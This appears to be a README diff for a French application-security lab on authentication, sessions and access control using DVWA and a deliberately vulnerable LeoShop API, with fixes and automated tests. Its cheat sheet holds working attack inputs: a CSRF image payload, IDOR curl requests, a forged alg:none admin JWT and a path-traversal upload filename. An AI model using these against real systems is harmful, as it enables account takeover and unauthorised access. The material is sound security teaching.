@@ -1,0 +1,173 @@
+# TP 3 — Authentification, sessions et contrôle d'accès
+ 
+Sécurité des applications · Jour 3
+ 
+TP pratique sur l'**authentification**, la **gestion de session** et le **contrôle d'accès**. On exploite des applications volontairement vulnérables (**DVWA** et **LeoShop v2**), puis on corrige le code et on le prouve par des tests.
+ 
+On passe de « ce que l'utilisateur envoie » (TP2) à « qui il est et ce qu'il a le droit de faire » : **OWASP A07** (défauts d'authentification) et **A01** (contrôle d'accès cassé).
+ 
+> ⚠️ **Cadre légal.** Travailler **uniquement** sur DVWA et LeoShop, en local, sur ses propres machines. Attaquer un système sans autorisation écrite est un délit (art. 323-1 du Code pénal : jusqu'à 3 ans de prison et 100 000 € d'amende).
+ 
+---
+ 
+## Prérequis
+ 
+- **Node.js ≥ 22** (LeoShop utilise `node:sqlite`) — `node --version`
+- **Docker** (pour DVWA)
+- **curl** (inclus dans Windows 10/11)
+- Un navigateur avec les outils de développement (F12)
+ 
+---
+ 
+## Mise en route
+ 
+### DVWA (Docker)
+ 
+```bash
+cd DVWA && docker compose up -d
+# http://localhost:4280   (admin / password)
+# Setup DVWA > Create / Reset Database, puis DVWA Security > Low
+```
+ 
+### LeoShop v2 (API Node.js)
+ 
+```bash
+mkdir leoshop-v2 && cd leoshop-v2
+npm init -y && npm install express@4
+# copier app.js dans ce dossier
+node app.js        # -> LeoShop v2 sur http://localhost:3000
+```
+ 
+> LeoShop v2 est une **API** : `http://localhost:3000` affiche « Cannot GET / », c'est normal. On l'interroge avec `curl`.
+> Sous Windows, envoyer les données en **formulaire** (plus simple que le JSON) : `curl -d "cle=valeur"`.
+ 
+---
+ 
+## Structure du TP
+ 
+| Partie | Sujet | Cible |
+|--------|-------|-------|
+| 0 | Recherche (OWASP A01/A07, cookies, JWT, IDOR, CSRF) | — |
+| 1 | Login et session faibles | DVWA |
+| 2 | CSRF et contournement d'autorisation | DVWA |
+| 3 | IDOR (accès aux données d'autrui) | LeoShop v2 |
+| 4 | Jeton faible et élévation de privilège (JWT `alg:none`) | LeoShop v2 |
+| 5 | Dépôt de fichier dangereux (upload) | LeoShop v2 |
+| 6 | Réparer le code | LeoShop v2 |
+| 7 | Tests de sécurité automatisés | LeoShop v2 |
+| 8 | Revue de code | LeoShop v2 |
+ 
+---
+ 
+## Aide-mémoire des attaques
+ 
+### Partie 1 — DVWA : login et session faibles
+ 
+- **Brute Force** : le message de la réponse distingue l'échec (`Username and/or password incorrect.`) de la réussite (`Welcome...`). Le compte `admin` a le mot de passe `password`.
+- **Weak Session IDs** : à chaque clic sur *Generate*, le cookie `dvwaSession` s'incrémente (1, 2, 3…). Valeurs **prévisibles** → un attaquant peut deviner la session d'un autre (session hijacking). Un bon ID de session doit être **long et aléatoire**.
+ 
+### Partie 2 — DVWA : CSRF
+ 
+Le formulaire de changement de mot de passe (Low) utilise un **GET sans jeton anti-CSRF**. Page malveillante :
+ 
+```html
+<img src="http://localhost:4280/vulnerabilities/csrf/?password_new=pirate123&password_conf=pirate123&Change=Change">
+```
+ 
+Ouverte pendant que la victime est connectée, son navigateur joint **automatiquement** son cookie de session → mot de passe changé. Parades : **jeton anti-CSRF** + cookie **`SameSite`**.
+ 
+### Partie 3 — LeoShop v2 : IDOR
+ 
+```bash
+# 1) se connecter en Léa, récupérer le jeton
+curl -s localhost:3000/login -d "email=lea@leoshop.fr&password=soleil2024"
+ 
+# 2) lire sa propre commande (n°1)
+curl -s --cookie "token=JETON" localhost:3000/commande/1
+ 
+# 3) lire la commande de l'admin (n°3) -> IDOR
+curl -s --cookie "token=JETON" localhost:3000/commande/3
+```
+ 
+La route `/commande/:id` ne vérifie pas le **propriétaire** de la commande → contrôle d'accès cassé (A01).
+ 
+### Partie 4 — LeoShop v2 : forge JWT `alg:none`
+ 
+Le serveur accepte un jeton dont l'entête indique `"alg":"none"` (aucune signature). Jeton admin forgé (entête `alg:none` + charge `role:admin` + signature vide) :
+ 
+```
+eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJsZWFAbGVvc2hvcC5mciIsInJvbGUiOiJhZG1pbiJ9.
+```
+ 
+```bash
+curl -s --cookie "token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJsZWFAbGVvc2hvcC5mciIsInJvbGUiOiJhZG1pbiJ9." localhost:3000/admin
+```
+ 
+→ renvoie tous les comptes. Deux fautes combinées : accepter `alg:none` **et** lire le rôle dans le jeton.
+ 
+### Partie 5 — LeoShop v2 : upload dangereux
+ 
+```bash
+# fichier non-image accepté (aucun contrôle d'extension)
+curl -s localhost:3000/avatar -d "filename=note.js&data=aGVsbG8="
+ 
+# path traversal : écrire hors du dossier avatars
+curl -s localhost:3000/avatar -d "filename=../../vole.txt&data=aGVsbG8="
+```
+ 
+Trois contrôles manquants : type réel (MIME), liste blanche d'extensions, nettoyage du nom (`../`). (+ limite de taille.)
+ 
+---
+ 
+## Corriger (Partie 6)
+ 
+| Faille | Correction |
+|--------|------------|
+| **IDOR** | `/commande/:id` ne répond que si `owner` = utilisateur connecté (ou admin). |
+| **JWT** | N'accepter que `HS256`, vérifier signature **et** expiration, refuser `alg:none`, secret fort. |
+| **Rôle** | Le rôle qui autorise `/admin` est **relu en base**, jamais pris dans le jeton. |
+| **Cookie** | Poser le cookie en `HttpOnly; SameSite=Strict` (+ `Secure` en HTTPS). |
+| **Upload** | Liste blanche d'extensions d'images, nom nettoyé (`path.basename`), taille limitée. |
+ 
+**Pourquoi relire le rôle en base ?** Le jeton vient du client : il peut être forgé ou périmé, donc il ne doit jamais faire autorité. La base est la **source de vérité** du serveur.
+ 
+---
+ 
+## Tests automatisés (Partie 7)
+ 
+LeoShop v2 doit tourner sur `http://localhost:3000`, puis :
+ 
+```bash
+node --test securite3.test.js
+```
+ 
+- Version **vulnérable** : 4 passent, **5 échouent** (cookie HttpOnly, IDOR, `alg:none`, mots de passe renvoyés, upload dangereux).
+- Version **corrigée** : **9/9 passent**.
+ 
+Un test qui rejoue l'attaque tourne à chaque modification du code et rattrape une **régression** qu'une relecture à l'œil laisserait passer.
+ 
+---
+ 
+## Ce qui reste à sécuriser après ce TP
+ 
+Corriger le contrôle d'accès et l'authentification est **nécessaire mais pas suffisant**. Restent notamment :
+ 
+- mots de passe **en clair** → **bcrypt / argon2** (salé) ;
+- **pas de HTTPS** → cookie et jeton circulent en clair ;
+- **pas de limite de tentatives** sur `/login` → brute-force ;
+- **gestion du secret** JWT (variable d'environnement, rotation) ;
+- **en-têtes de sécurité** (`helmet`, CSP, HSTS).
+ 
+Défense en profondeur : aucune couche ne suffit seule.
+ 
+---
+ 
+## Fichiers du projet
+ 
+- `app.js` — LeoShop v2 (API vulnérable, à corriger en Partie 6)
+- `securite3.test.js` — tests de sécurité (lanceur intégré de Node)
+- `README.md` — ce fichier
+ 
+---
+ 
+*TP réalisé dans un cadre pédagogique sur des applications volontairement vulnérables (DVWA, OWASP ; LeoShop, support de cours).*
